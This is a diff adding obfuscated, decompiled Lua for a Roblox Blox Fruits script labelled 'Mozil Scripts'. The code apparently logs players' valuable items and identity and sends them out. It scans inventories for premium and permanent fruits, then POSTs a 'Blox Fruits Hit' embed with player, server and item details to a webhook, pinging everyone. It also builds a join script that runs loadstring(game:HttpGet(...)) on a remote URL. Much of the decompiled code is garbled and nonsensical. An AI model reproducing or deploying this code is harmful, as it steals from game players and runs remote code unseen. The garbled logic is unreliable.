+		r1[46] = "\145&b\135\228\128";
+		r1[45] = r1[44](r1[46], r1[47]);
+		r1[12] = nil;
+		r1[47] = "\026\186\184\218\252\222";
+		r1[42] = r1[43][r1[45]];
+		r1[44] = r74_local;
+		r1[45] = callback_fn_28_ref_3;
+		r1[46] = r1[45](r1[47], r1[48]);
+		r1[48] = " \135d\127";
+		r1[43] = r1[44][r1[46]];
+		r1[45] = r74_local;
+		r1[46] = callback_fn_28_ref_3;
+		r1[47] = r1[46](r1[48], r1[49]);
+		r1[44] = r1[45][r1[47]];
+		r1[49] = "\005\203\n\214";
+		r1[46] = r74_local;
+		r1[47] = callback_fn_28_ref_3;
+		r1[48] = r1[47](r1[49], r1[50]);
+		r1[45] = r1[46][r1[48]];
+		r1[50] = "W\238,\178\187\173\253\027";
+		r1[47] = r74_local;
+		r1[48] = callback_fn_28_ref_3;
+		r1[49] = r1[48](r1[50], r1[51]);
+		r1[46] = r1[47][r1[49]];
+		r1[25] = {
+				r1[26],
+				r1[27],
+				r1[28],
+				r1[29],
+				r1[30],
+				r1[31],
+				r1[32],
+				r1[33],
+				r1[34],
+				r1[35],
+				r1[36],
+				r1[37],
+				r1[38],
+				r1[39],
+				r1[40],
+				r1[41],
+				r1[42],
+				r1[43],
+				r1[44],
+				r1[45],
+				r1[46],
+			};
+		r1[39] = 18989094363786;
+		r1[38] = "\184\230\197\rW";
+		cell_24 = r1[25];
+		r1[30] = function(arg1)
+				local ret_reg = cell_16();
+				tostring(ret_reg);
+				return cMsCkKjRGdngJ;
+			end;
+		r1[27] = function(arg1)
+				local type_fn, callback_fn_28_ref_3_ref, message;
+				local ret_reg = vector_2_ref_2();
+				local pairs_fn = pairs;
+				for key, value in pairs(ret_reg) do
+					type_fn = value.Type;
+					callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+					message = "Q-\130\215\237\206a";
+					pairs_fn = value.Type == "Premium";
+					if value.Type == "Premium" then
+						type_fn = value.DisplayName;
+						if not value.DisplayName then
+							if not value.Name then
+								callback_fn_28_ref_3("", 20794189080019);
+							end;
+						end;
+						pairs_fn = type_fn:lower();
+						message = "N\177\147\1499\217\190\017\192";
+						type_fn = pairs_fn;
+						callback_fn_28_ref_3_ref = true;
+						pairs_fn = pairs_fn:find("permanent", 1, true);
+						if pairs_fn then
+							pairs_fn = ipairs;
+							message = { ipairs(cell_24) };
+							callback_fn_28_ref_3_ref, message = message[1](message[2], message[3]);
+							if callback_fn_28_ref_3_ref then
+								while true do
+									pairs_fn = type_fn:find(message, 1, true);
+									if pairs_fn then
+										break;
+									end;
+								end;
+								return ja2Iy5W3kRkgO;
+							else
+ 
+							end;
+						end;
+					end;
+				end;
+				return tpXMvHVl5q3S9F;
+			end;
+		r1[29] = function(arg1, arg2, arg3, arg4)
+				local ret_reg = vector_2_ref_2();
+				for key, value in pairs(ret_reg) do
+					while not (value.Type == "Mutated Fruit") do
+ 
+					end;
+					return LY2vDmEUTd865P;
+				end;
+				return nil;
+			end;
+		cell_25 = r1[27];
+		r1[28] = function(arg1, arg2, arg3, arg4, arg5)
+				local display_name_fn;
+				local ret_reg = vector_2_ref_2();
+				local flag = false;
+				local flag_2 = false;
+				local pairs_fn = pairs;
+				for key, value in pairs(ret_reg) do
+					display_name_fn = value.DisplayName;
+					if not value.DisplayName then
+						if not value.Name then
+							callback_fn_28_ref_3("", 3230584440288);
+						end;
+					end;
+					pairs_fn = display_name_fn:lower();
+					display_name_fn = pairs_fn;
+					pairs_fn = pairs_fn:find("dragon", 1, true);
+					if pairs_fn then
+						if value.Type == "Premium" then
+							display_name_fn.find(display_name_fn, "permanent", 1, true);
+						end;
+					end;
+				end;
+				if flag then
+					return true, true;
+				else
+					if flag_2 then
+						return true, false;
+					else
+						return false, false;
+					end;
+				end;
+			end;
+		cell_26 = r1[28];
+		cell_27 = r1[29];
+		cell_28 = r1[30];
+		r1[32] = function(arg1, arg2, arg3, arg4, arg5)
+				local r27_local, r38_local, r26, items, r74, items_2, items_3, r20, r38, items_4, items_5, r10, items_6, r57, items_7, r53, r55, r96, items_8, callback_fn_28_ref_3_ref, r66, r95, r90, message, r34;
+				local callback_fn_ref_2_ref = callback_fn_ref_2;
+				local pc = not callback_fn_ref_2;
+				if not callback_fn_ref_2 then
+					return;
+				else
+					callback_fn_ref_2_ref = cell_29();
+					r20 = callback_fn_ref_2_ref;
+					r38 = cell_19();
+					items_4 = { name = "\240\159\155\160\239\184\143 How to use?", value = r38, inline = false };
+					r96 = cell_18();
+					items_5 = { name = "\240\159\146\187 Server Info", value = r96, inline = false };
+					r53 = cell_20(true);
+					r90 = 14750277507796;
+					items_7 = { name = "\240\159\147\131 Player Info", value = r53, inline = false };
+					r55 = cell_10();
+					items_6 = { name = "\240\159\147\161 Player Status", value = r55, inline = false };
+					r66 = cell_23(900);
+					items_8 = { name = "\240\159\146\176 Valuable Items", value = r66, inline = false };
+					message = "\008B&\179\163k";
+					r10 = cell_28();
+					callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+					r95 = 14750277507796;
+					r38 = { name = "\240\159\147\156 Join Script", value = r10, inline = false };
+					items = {
+							items_4,
+							items_5,
+							items_7,
+							items_6,
+							items_8,
+							r38,
+						};
+					items_6 = { text = "Mozil Scripts - Blox Fruits" };
+					pc = {
+							title = "MozilOnTop \226\128\162 Blox Fruits Hit [<:mozil2:1438776373434122351>]",
+							color = 7101671,
+							fields = items,
+							image = message or nil,
+							footer = items_6,
+						};
+					r74 = pc;
+					r57 = 2713864865007;
+					items_5 = cell_20(false);
+					items_2 = { name = "\240\159\147\131 Player Info", value = items_5, inline = false };
+					items_7 = cell_23(900);
+					items_3 = { name = "\240\159\146\176 Valuable Items", value = items_7, inline = false };
+					callback_fn_ref_2_ref = { items_2, items_3 };
+					r10 = "\"\199\127\004\003{";
+					r53 = r74_local;
+					r55 = callback_fn_28_ref_3;
+					r66 = 2713864865007;
+					callback_fn_ref_2_ref = {
+							title = pc.title,
+							color = pc.color,
+							fields = callback_fn_ref_2_ref,
+							image = pc.image,
+							footer = pc.footer,
+						};
+					items_3 = callback_fn_ref_2_ref;
+					r96 = 6007802088173;
+					r26 = nil;
+					items = nil;
+					items_4 = items_6_ref;
+					items_7 = r74_local;
+					items_6 = callback_fn_28_ref_3;
+					r38 = "";
+					items_8 = callback_fn_28_ref_3("", 6007802088173);
+					items_5 = r74_local[items_8];
+					callback_fn_ref_2_ref = items_6_ref ~= r74_local[items_8];
+					if items_6_ref ~= r74_local[items_8] then
+						items_4 = "game";
+						items_5 = "bloxfruits";
+						items_7 = "script";
+						items_6 = "bf_trade";
+						items_8 = "placeId";
+						r38 = game.PlaceId;
+						r96 = "jobId";
+						r10 = pc;
+						r53 = tostring;
+						r66 = r13_local;
+						if not r13_local then
+							callback_fn_28_ref_3("", 7389134671216);
+						end;
+						r55 = r53(r66);
+						callback_fn_28_ref_3_ref = r10;
+						callback_fn_ref_2_ref = {
+								[items_4] = items_5,
+								[items_7] = items_6,
+								[items_8] = r38,
+								[r96] = r55,
+								userId = local_player_fn or 0,
+								username = local_player_fn,
+							};
+						r38 = { "everyone" };
+						items_6 = { parse = r38 };
+						r57 = 7905693699681;
+						r38 = { r74 };
+						r10 = "\182BO0\171\149\192Jb%";
+						r53 = r74_local;
+						r55 = callback_fn_28_ref_3;
+						r66 = 7905693699681;
+						callback_fn_ref_2_ref = {
+								content = r20,
+								allowed_mentions = items_6,
+								embeds = r38,
+								mozil_meta = callback_fn_ref_2_ref,
+							};
+						message_2_ref.JSONEncode(message_2_ref, callback_fn_ref_2_ref);
+						r38 = function(arg1, arg2, arg3)
+								local args;
+								cell_9(items_6_ref);
+								return (unpack or table.unpack)(args);
+							end;
+						r96 = { pcall(r38) };
+						items_8 = r96[2];
+						r96 = not r96[1];
+						if not (not (not (not (not (not (not r96[1])[1])[1])[1])[1])[1])[1] then
+							warn("[BF Trade] Webhook POST failed:", items_8);
+						else
+							r38_local = nil;
+							r53 = type(items_8);
+							r55 = r74_local;
+							r96 = "table";
+							if r53 == "table" then
+								if not items_8.Body then
+									if not items_8.body then
+										if not items_8.responseBody then
+											if not items_8.ResponseBody then
+												callback_fn_28_ref_3("", 16795555487373);
+											end;
+										end;
+									end;
+								end;
+							else
+								r96 = tostring;
+								r55 = items_8;
+								if not items_8 then
+									callback_fn_28_ref_3("", 30947296032842);
+								end;
+								r96(r55);
+							end;
+							r10 = r74_local;
+							r57 = callback_fn_28_ref_3;
+							callback_fn_28_ref_3_ref = callback_fn_28_ref_3("", 29113378534644);
+							r66 = r74_local[callback_fn_28_ref_3_ref];
+							r96 = r38_local ~= r74_local[callback_fn_28_ref_3_ref];
+							if r38_local ~= r74_local[callback_fn_28_ref_3_ref] then
+								r10 = function(arg1, arg2, arg3, arg4)
+										local args;
+										return (unpack or table.unpack)(args);
+									end;
+								r57 = { pcall(r10) };
+								r96 = r57[1];
+								r66 = r57[2];
+								if r57[1] then
+									type(r66);
+								end;
+								if r96 then
+									if r66.id then
+										tostring(r66.id);
+										tostring(r66.channel_id);
+									end;
+								end;
+							end;
+						end;
+					else
+						warn("[BF Trade] No webhook configured, skip main embed");
+					end;
+					if items then
+						items_5 = cell_6(items_6_ref);
+						if items_5 then
+							cell_8(items_5, items, r26, r74);
+						end;
+					end;
+					r55 = 5390397508046;
+					items_5 = items_6_ref_2;
+					r96 = "";
+					r27_local = r74_local;
+					items_8 = callback_fn_28_ref_3;
+					r38_local = callback_fn_28_ref_3("", 5390397508046);
+					items_7 = r74_local[r38_local];
+					if items_6_ref_2 ~= r74_local[r38_local] then
+						items_5 = os.time();
+						r27_local = tostring(items_5);
+						r55 = tostring(local_player_fn.UserId);
+						r90 = { math.random(1, 10000000) };
+						r95 = tostring((unpack or table.unpack)(r90));
+						r34 = tostring(r13_local);
+						items_7 = {
+								game = "bloxfruits",
+								user_id = local_player_fn.UserId,
+								username = local_player_fn.Name,
+								place_id = place_id,
+								job_id = r34,
+								ts = items_5,
+								nonce = r27_local .. ("-" .. (r55  .. ("-" .. r95))),
+								public_embeds = { items_3 },
+							};
+						r96 = { cell_26() };
+						items_8 = r96[1];
+						cell_25();
+						cell_27();
+						if items_8 then
+							items_7.top_embeds = { items_3 };
+						end;
+						message_2_ref.JSONEncode(message_2_ref, items_7);
+						message = function(arg1, arg2, arg3, arg4)
+								local args;
+								cell_9(items_6_ref_2);
+								return (unpack or table.unpack)(args);
+							end;
+						r90 = { pcall(message) };
+						r95 = r90[2];
+						if not r90[1] then
+							warn("[BF Trade] Protector POST failed:", r95);
+						end;
+					end;
+					return;
+				end;
+			end;
+		r1[31] = function(arg1, arg2, arg3, arg4, arg5)
+				local ret_reg = cell_16();
+				local r20 = ret_reg;
+				ret_reg = tostring(r13_local);
+				r74 = ret_reg;
+				ret_reg = tostring(game.PlaceId);
+				local r78 = tostring(r20);
+				local text = "\"\n";
+				local text_2 = "getgenv().USER = \"";
+				local name = local_player_fn.Name;
+				local text_3 = "\"\n";
+				local message = "loadstring(game:HttpGet(\"";
+				local r7 = "getgenv().JOBID = \"" .. (r74  .. ("\"\n" .. ("getgenv().SEA = \"" .. (r78  .. ("\"\n" .. ("getgenv().PLACEID = \"" .. (ret_reg .. ("\"\n" .. ("getgenv().USER = \"" .. (local_player_fn.Name .. ("\"\n" .. ("loadstring(game:HttpGet(\"" .. (join_script_url .. "\"))()")))))))))))));
+				local items = { cell_21() };
+				ret_reg = vector_2_ref_2();
+				for key, value in pairs(ret_reg) do
+					(text_2  .. (12025472144863  .. (text_3  .. (message .. (join_script_url .. "\"))()")))))(12025472144863  .. (text_3  .. (message .. (join_script_url .. "\"))()"))), 12025472144863);
+					text_3 = "F\148f\232\168";
+					name = callback_fn_28_ref_3;
+					callback_fn_28_ref_3("F\148f\232\168", message .. (join_script_url .. "\"))()"));
+					text = 0  .. (callback_fn_28_ref_3  .. ("F\148f\232\168" .. (message .. (join_script_url .. "\"))()")))) or 0;
+					text_2 = 0;
+					if (0  .. (callback_fn_28_ref_3  .. ("F\148f\232\168" .. (message .. (join_script_url .. "\"))()")))) or 0) > 0 then
+						message = "\143`\167\246Duk9\2238\189";
+						text_3 = callback_fn_28_ref_3;
+						callback_fn_28_ref_3("\143`\167\246Duk9\2238\189", join_script_url .. "\"))()");
+						name = (callback_fn_28_ref_3  .. ("\143`\167\246Duk9\2238\189" .. (join_script_url .. "\"))()")))["\143`\167\246Duk9\2238\189" .. (join_script_url .. "\"))()")];
+						if not ((callback_fn_28_ref_3  .. ("\143`\167\246Duk9\2238\189" .. (join_script_url .. "\"))()")))["\143`\167\246Duk9\2238\189" .. (join_script_url .. "\"))()")] .. (callback_fn_28_ref_3  .. ("\143`\167\246Duk9\2238\189" .. (join_script_url .. "\"))()")))) then
+							message = callback_fn_28_ref_3;
+							callback_fn_28_ref_3(join_script_url, "\"))()");
+							if not ((callback_fn_28_ref_3  .. (join_script_url .. "\"))()"))[join_script_url .. "\"))()"] .. (callback_fn_28_ref_3  .. (join_script_url .. "\"))()"))) then
+								(message .. (join_script_url .. "\"))()"))(join_script_url .. "\"))()", join_script_url);
+							end;
+						end;
+						message = 29605951337946;
+						text_2 = ("lower" .. (name .. (text_3  .. (29605951337946  .. (join_script_url .. "\"))()"))))).lower(("lower" .. (name .. (text_3  .. (29605951337946  .. (join_script_url .. "\"))()"))))).lower .. (name .. (text_3  .. (29605951337946  .. (join_script_url .. "\"))()")))));
+						text_3 = (text_3  .. (29605951337946  .. (join_script_url .. "\"))()")))(29605951337946  .. (join_script_url .. "\"))()"), 29605951337946);
+						if text .. (text_2  .. (r74_local .. (text_3  .. (29605951337946  .. (join_script_url .. "\"))()"))))) == r74_local .. (text_3  .. (29605951337946  .. (join_script_url .. "\"))()"))) then
+							message = (message .. (join_script_url .. "\"))()"))(join_script_url .. "\"))()", join_script_url);
+							text_2.find(text_2, 1  .. (message .. (join_script_url .. "\"))()")), 1, message .. (join_script_url .. "\"))()"));
+							callback_fn_28_ref_3(join_script_url, "\"))()");
+							((true .. (join_script_url .. "\"))()"))[join_script_url .. "\"))()"] .. (true .. (join_script_url .. "\"))()")))(text_2, (true .. (join_script_url .. "\"))()"))[join_script_url .. "\"))()"], true .. (join_script_url .. "\"))()"), true);
+						else
+							(message .. (join_script_url .. "\"))()"))(join_script_url .. "\"))()", join_script_url);
+						end;
+					end;
+				end;
+				local r27 = nil;
+				if nil then
+					return r27  .. ("\n" .. r7);
+				else
+					return r7;
+				end;
+			end;
+		r1[22] = nil;
+		r1[10] = nil;
+		r1[28] = nil;
+		r1[34] = "task";
+		cell_30 = r1[32];
+		r1[33] = env[r1[34]];
+		r1[35] = r74_local;
+		r1[36] = callback_fn_28_ref_3;
+		r1[24] = nil;
+		r1[23] = nil;
+		r1[21] = nil;
+		r1[37] = r1[36](r1[38], r1[39]);
+		r1[4] = nil;
+		r1[25] = nil;
+		r1[34] = r1[35][r1[37]];
+		r1[32] = r1[33][r1[34]];
+		r1[34] = function(arg1, arg2)
+				local values = { pcall(cell_30) };
+				local r20 = values[2];
+				if not values[1] then
+					warn("[BF Trade] Inventory embed error:", r20);
+				end;
+				return;
+			end;
+		r1[30] = nil;
+		r1[17] = nil;
+		r1[20] = nil;
+		r1[27] = nil;
+		r1[9] = nil;
+		r1[19] = nil;
+		r1[29] = nil;
+		r1[31] = nil;
+		r1[11] = nil;
+		r1[26] = nil;
+		r1[33] = r1[32](r1[34]);
+		return;
+	end;
+else
+	env.bypassJobId = game.JobId;
+end;
